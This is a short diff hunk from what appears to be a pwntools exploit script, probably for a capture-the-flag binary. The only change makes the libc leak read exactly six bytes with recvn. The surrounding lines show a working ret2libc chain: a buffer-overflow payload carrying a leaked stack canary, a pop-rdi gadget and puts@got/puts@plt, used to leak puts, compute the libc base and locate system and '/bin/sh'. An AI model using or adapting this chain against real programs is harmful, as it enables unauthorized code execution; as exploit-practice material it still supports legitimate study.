@@ -51,7 +51,7 @@ payload1 = (b'A'*0x38)+canary+(b'A'*0x8)+pop_rdi_ret+puts_got+puts_plt+main
 p.sendlineafter(b'Buf: ', payload1)
 
 # get libc_base
-puts_addr = u64(p.recv(6).ljust(8, b'\x00'))
+puts_addr = u64(p.recvn(6).ljust(8, b'\x00'))
 libc_base = puts_addr - puts_off
 system_addr = p64(libc_base + system_off)
 binsh_addr = p64(libc_base + binsh_off)
